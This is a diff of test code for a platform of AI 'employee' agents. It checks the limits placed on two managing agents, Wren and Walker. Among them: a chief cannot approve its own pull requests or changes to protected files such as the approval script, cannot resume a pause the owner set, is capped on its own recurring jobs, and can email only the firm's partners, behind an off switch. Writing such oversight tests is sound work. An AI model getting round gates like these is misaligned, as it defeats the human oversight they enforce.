+  expect(told.body).toMatchObject({ ok: false, code: "NOT_SENT", reason: expect.stringContaining("WP_OS_AI_EMAIL_PARTNERS is off") });
+  expect(google).toHaveLength(0);
+  const walkerWake = await session("aie_walker", scooter.email, "SCHEDULE");
+  expect((await change(walkerWake, "gmail", "POST", "messages/m1/modify", { removeLabelIds: ["INBOX"] })).body.code).toBe("PARTNER_YES_REQUIRED");
+  const walkerTyped = await session("aie_walker", scooter.email, "PAGE");
+  expect((await change(walkerTyped, "gmail", "POST", "messages/m1/modify", { removeLabelIds: ["INBOX"] })).body.ok).toBe(true);
+});
+
+it("mandate: Wren pauses a managed agent's job; neither chief touches a daily wake or the other chief's own work", async () => {
+  expect(mayChange("aie_wren", { job_key: "porter_weekly", target_id: "aie_porter", payload_json: "{}" }, "aie_wren")).toBe(true);
+  expect(mayChange("aie_walker", { job_key: "porter_weekly", target_id: "aie_porter", payload_json: "{}" }, "aie_wren")).toBe(false);
+  expect(mayChange("aie_wren", { job_key: "walker_daily_wake", target_id: "aie_walker", payload_json: "{}" }, "aie_wren")).toBe(false);
+  expect(mayChange("aie_walker", { job_key: "wren_own_x", target_id: "aie_wren", payload_json: '{"session":"OWN"}' }, null)).toBe(false);
+  expect(mayChange("aie_walker", { job_key: "walker_own_x", target_id: "aie_walker", payload_json: '{"session":"OWN"}' }, "aie_wren")).toBe(true);
+  // Wren manages Walker, but his own recurring work is his alone (review 3, 11).
+  expect(mayChange("aie_wren", { job_key: "walker_own_x", target_id: "aie_walker", payload_json: '{"session":"OWN"}' }, "aie_wren")).toBe(false);
+  expect(chiefMayChange("aie_wren", "SCHEDULE")).toBe(true);
+  expect(chiefMayChange("aie_wren", "HANDOFF")).toBe(false);
+  expect(chiefMayChange("aie_walker", "SCHEDULE")).toBe(false);
+  expect(chiefMayChange("aie_walker", "EMAIL")).toBe(true);
+  // A pause the owner set stays hers: Wren cannot resume it, though she can resume her own pause.
+  const run = await session("aie_wren", owner.email);
+  const agentJob = await db.db.prepare(`SELECT j.job_key FROM scheduled_job j JOIN ai_employee_profile p ON p.ai_employee_id = j.target_id
+    WHERE p.manager_employee_id = 'aie_wren' AND j.target_id NOT IN ('aie_wren', 'aie_walker') AND j.target_kind = 'EMPLOYEE'
+      AND j.status = 'ACTIVE' AND j.job_key NOT LIKE '%_daily_wake' ORDER BY j.job_key LIMIT 1`).first<string>("job_key");
+  expect(agentJob).toBeTruthy();
+  await db.db.prepare("UPDATE scheduled_job SET status = 'PAUSED', pause_reason = 'Owner: holding this for now' WHERE job_key = ?").bind(agentJob).run();
+  expect((await tool(run, "schedule_work", { op: "resume", job_key: agentJob, reason: "Looks fine to me" })).body.code).toBe("PAUSED_BY_SOMEONE_ELSE");
+  await db.db.prepare("UPDATE scheduled_job SET status = 'ACTIVE', pause_reason = NULL WHERE job_key = ?").bind(agentJob).run();
+  expect((await tool(run, "schedule_work", { op: "pause", job_key: agentJob, reason: "Its output is stale" })).body).toMatchObject({ ok: true, status: "PAUSED" });
+  expect((await tool(run, "schedule_work", { op: "resume", job_key: agentJob, reason: "Fixed upstream" })).body).toMatchObject({ ok: true, status: "ACTIVE" });
+  // At most 20 recurring jobs of her own; the 21st is refused (follow-up 13).
+  const already = await db.db.prepare(`SELECT COUNT(*) AS n FROM scheduled_job WHERE target_id = 'aie_wren' AND status <> 'RETIRED'
+    AND json_extract(payload_json, '$.session') = 'OWN'`).first<number>("n");
+  for (let i = already ?? 0; i < 20; i++) {
+    expect((await tool(run, "schedule_work", { op: "add", words: `Fixture recurring note ${i}.`, every: "day", at: "07:00" })).body.ok).toBe(true);
+  }
+  expect((await tool(run, "schedule_work", { op: "add", words: "One more fixture note.", every: "day", at: "07:00" })).body.code).toBe("OWN_WORK_LIMIT");
+});
+
+it("KEEP: Wednesday prep, the morning brief, Walker's monthly note and the weekly hire search are untouched by the chiefs' work", async () => {
+  // Their outputs are proven by their own suites (meetingPrep, briefServed, productionsHire, employeesActLikeAgents);
+  // this proves the chief PR left each job on its own path: present, not retired, and not turned into a chief session.
+  const { results } = await db.db.prepare(`SELECT job_key, status, payload_json FROM scheduled_job
+    WHERE job_key IN ('wednesday_prep', 'morning_brief_schedule', 'productions_monthly', 'productions_hire_search') ORDER BY job_key`)
+    .all<{ job_key: string; status: string; payload_json: string }>();
+  expect(results.map((r) => r.job_key)).toEqual(["morning_brief_schedule", "productions_hire_search", "productions_monthly", "wednesday_prep"]);
+  for (const job of results) {
+    // The morning brief has been served on request since 0211 (tests/jobs.test.ts "_morning_brief"); its old clock job
+    // stays retired, exactly as on main.
+    if (job.job_key === "morning_brief_schedule") expect(job.status).toBe("RETIRED");
+    else expect(job.status, job.job_key).not.toBe("RETIRED");
+    expect(JSON.parse(job.payload_json || "{}").session, job.job_key).toBeUndefined();
+  }
+  const wakes = await db.db.prepare("SELECT status FROM scheduled_job WHERE job_key IN ('wren_daily_wake', 'walker_daily_wake')").all<{ status: string }>();
+  expect(wakes.results.map((w) => w.status)).toEqual(["PAUSED", "PAUSED"]);
+});
+
+it("the Scooter watch: Wren reads its last day, and a watch that produced nothing is said as NOT RUNNING", () => {
+  const dir = mkdtempSync(join(tmpdir(), "watch-fixture-"));
+  try {
+    const now = Date.UTC(2026, 10, 28, 12, 0, 0);
+    expect(scooterWatchNote(dir, now)).toContain("NOT RUNNING: the Scooter watch has no run log since ever");
+    mkdirSync(join(dir, "state"));
+    writeFileSync(join(dir, "20261128T080000Z.log"), "");
+    expect(scooterWatchNote(dir, now)).toContain("NOT RUNNING: the Scooter watch has no run log since 2026-11-28T08:00:00.000Z");
+    writeFileSync(join(dir, "20261128T114500Z.log"), "");
+    writeFileSync(join(dir, "state", "report.log"), "2026-11-28T11:00:00Z sent id=fixture subject=\"Partner tail: fixture\"\n    errno: -3008,\n2026-11-20T11:00:00Z old line\n");
+    writeFileSync(join(dir, "state", "report-20261128T110000Z.txt"), "Fixture tail report");
+    const note = scooterWatchNote(dir, now);
+    expect(note).toContain("Running: last check 2026-11-28T11:45:00.000Z, 2 checks in 24 h.");
+    expect(note).toContain("Last 24 h of tail outcomes (1):");
+    expect(note).not.toContain("old line");
+    expect(note).toContain("Fixture tail report");
+    writeFileSync(join(dir, "state", "check-failures"), "5");
+    expect(scooterWatchNote(dir, now)).toContain("NOT RUNNING CLEANLY: 5 failed check(s)");
+  } finally { rmSync(dir, { recursive: true, force: true }); }
+});
+
+it("Wren approves only a managed agent's own PR: its stamp on branch and every commit; one login (seq23) opens them all", async () => {
+  const keys = generateKeyPairSync("ed25519");
+  const privateKey = keys.privateKey.export({ type: "pkcs8", format: "pem" }).toString();
+  const publicKey = keys.publicKey.export({ type: "spki", format: "pem" }).toString();
+  const head = "b".repeat(40);
+  // A real agent Wren manages, as the Worker answers for it.
+  const wren = await session("aie_wren", owner.email);
+  const managed = await db.db.prepare(`SELECT e.id FROM ai_employee e JOIN ai_employee_profile p ON p.ai_employee_id = e.id
+    WHERE p.manager_employee_id = 'aie_wren' AND e.id NOT IN ('aie_wren', 'aie_walker') AND e.status <> 'RETIRED' ORDER BY e.id LIMIT 1`).first<string>("id");
+  const answer = (await tool(wren, "approve", { agent: managed })).body as { ok: boolean; agent: string; stamp: string; branch: string };
+  expect(answer).toMatchObject({ ok: true, chief: "wren", agent: managed });
+  const { stamp, branch } = answer;
+  const stamped = `Fix copy\n\nCo-Authored-By: ${stamp}`;
+  const fixture = (o: { ref?: string; message?: string; file?: string; priorRef?: string; merged?: string | null } = {}) => {
+    const posted: string[] = [];
+    const pr = { state: "open", base: { ref: "main" }, head: { sha: head, ref: o.ref ?? `${branch}/fix-copy` }, user: { login: "seq23" }, commits: 1, changed_files: 1 };
+    const gh = async (_token: string, args: string[], input?: string) => {
+      const endpoint = args[1]!;
+      if (args.includes("POST")) { posted.push(JSON.parse(input!).body); return "{}"; }
+      if (endpoint.endsWith("/pulls/21")) return JSON.stringify(pr);
+      if (endpoint.includes("/pulls/21/commits")) return JSON.stringify([[{ commit: { message: o.message ?? stamped } }]]);
+      if (endpoint.includes("/pulls/21/files")) return JSON.stringify([[{ filename: o.file ?? "src/client/pages/CalendarPage.tsx" }]]);
+      if (endpoint.endsWith("/pulls/9")) return JSON.stringify({ merged_at: o.merged === undefined ? "2026-11-01T00:00:00Z" : o.merged,
+        user: { login: "seq23" }, head: { ref: o.priorRef ?? `${branch}/earlier` } });
+      throw new Error(endpoint);
+    };
+    return { posted, run: (change: unknown = { number: 21, agent: managed, prior_merged_pull: 9, looked_at: "the fixture diff and its CI" }, provenance: unknown = answer) =>
+      approveManagedWork(change, { project: "fixture/work", pullsToken: "fixture-pulls", privateKey, provenance: provenance as never }, { gh, currentLease: async () => true }) };
+  };
+  const good = fixture();
+  expect(await good.run()).toMatchObject({ ok: true, head });
+  const signoff = (o: { branch?: string; messages?: string[]; comments?: string[] } = {}) => chiefSignoff({ repo: "fixture/work", number: 21, head,
+    branch: o.branch ?? `${branch}/fix-copy`, isolatedFork: false, messages: o.messages ?? [stamped],
+    paths: ["src/client/pages/CalendarPage.tsx"], body: "", comments: o.comments ?? good.posted, publicKey });
+  expect(signoff()).toBeNull();
+  // The signed PASS does not travel to someone else's PR: another branch or a commit without the agent's stamp.
+  expect(signoff({ branch: "builder/fix-copy" })).toBe("CHIEF_APPROVAL_RECORD_REQUIRED");
+  expect(signoff({ messages: [stamped, "Scooter's own change"] })).toBe("CHIEF_APPROVAL_RECORD_REQUIRED");
+  // Builder, Scooter-watch and Scooter PRs (same login, no agent stamp) are not the agent's work.
+  expect((await fixture({ ref: "builder/fix" }).run()).code).toBe("NOT_THE_AGENTS_WORK");
+  expect((await fixture({ message: "Fix copy" }).run()).code).toBe("NOT_THE_AGENTS_WORK");
+  expect((await fixture({ ref: "wren/fix" }).run()).code).toBe("OWN_WORK");
+  expect((await fixture({ message: `${stamped}\nCo-Authored-By: Wren <wren@joinwestpeek.com>` }).run()).code).toBe("OWN_WORK");
+  expect((await fixture({ file: "scripts/chiefs/approve.mjs" }).run()).code).toBe("PROTECTED_PATH");
+  for (const file of ["src/shared/ai/contentClass.ts", "scripts/lib/model-roles.mjs", "scripts/lib/codex-seat.mjs"]) {
+    expect((await fixture({ file }).run()).code, file).toBe("PROTECTED_PATH");
+  }
+  expect((await fixture({ merged: null }).run()).code).toBe("FIRST_PR_NEEDS_REVIEW");
+  expect((await fixture({ priorRef: "builder/earlier" }).run()).code).toBe("FIRST_PR_NEEDS_REVIEW");
+  // Without the Worker's answer for this agent nothing is signed.
+  expect((await fixture().run(undefined, { agent: "aie_other", stamp, branch })).code).toBe("NOT_A_MANAGED_AGENT");
+  expect((await fixture().run(undefined, null)).code).toBe("NOT_A_MANAGED_AGENT");
+  for (const f of [fixture({ ref: "wren/fix" }), fixture({ message: "Fix copy" }), fixture({ file: "scripts/chiefs/approve.mjs" }), fixture({ merged: null })]) {
+    await f.run();
+    expect(f.posted).toEqual([]);
+  }
+  // The Worker names a stamp only for an agent Wren manages: never a chief, never Walker, never an unknown id.
+  for (const agent of ["aie_wren", "aie_walker", "aie_nobody_here"]) expect((await tool(wren, "approve", { agent })).body.code, agent).toBe("NOT_A_MANAGED_AGENT");
+  // A real agent she does not manage gets no stamp either.
+  await db.db.prepare("UPDATE ai_employee_profile SET manager_employee_id = NULL WHERE ai_employee_id = ?").bind(managed).run();
+  try {
+    expect((await tool(wren, "approve", { agent: managed })).body.code).toBe("NOT_A_MANAGED_AGENT");
+  } finally {
+    await db.db.prepare("UPDATE ai_employee_profile SET manager_employee_id = 'aie_wren' WHERE ai_employee_id = ?").bind(managed).run();
+  }
+  const walker = await session("aie_walker", scooter.email, "PAGE");
+  expect((await tool(walker, "approve", { agent: managed })).body.code).toBe("TEAM_MANAGER_REQUIRED");
+});
+
+it("'Walker, tell Scooter …': a chief emails the partners and nobody else; Walker only on a turn Scooter wrote", async () => {
+  const msg = (to: string[]) => ({ to, what: "fixture venue change", summary: "The fixture venue moved to Friday.", points: ["Friday, 6 PM"] });
+  const wren = await session("aie_wren", owner.email);
+  expect((await tool(wren, "tell_partner", msg(["outsider@example.test"]))).body.code).toBe("OUTSIDE_THE_FIRM");
+  expect((await tool(wren, "tell_partner", msg([scooter.email, "outsider@example.test"]))).body.code).toBe("OUTSIDE_THE_FIRM");
+  // A partner address reaches the one partner lane, which still answers to the firm's own switch (off in tests).
+  const told = await tool(wren, "tell_partner", msg([scooter.email]));
+  expect(told.body).toMatchObject({ ok: false, code: "NOT_SENT", reason: expect.stringContaining("WP_OS_AI_EMAIL_PARTNERS is off") });
+  const wake = await session("aie_walker", scooter.email, "SCHEDULE");
+  expect((await tool(wake, "tell_partner", msg([owner.email]))).body.code).toBe("PARTNER_YES_REQUIRED");
+});
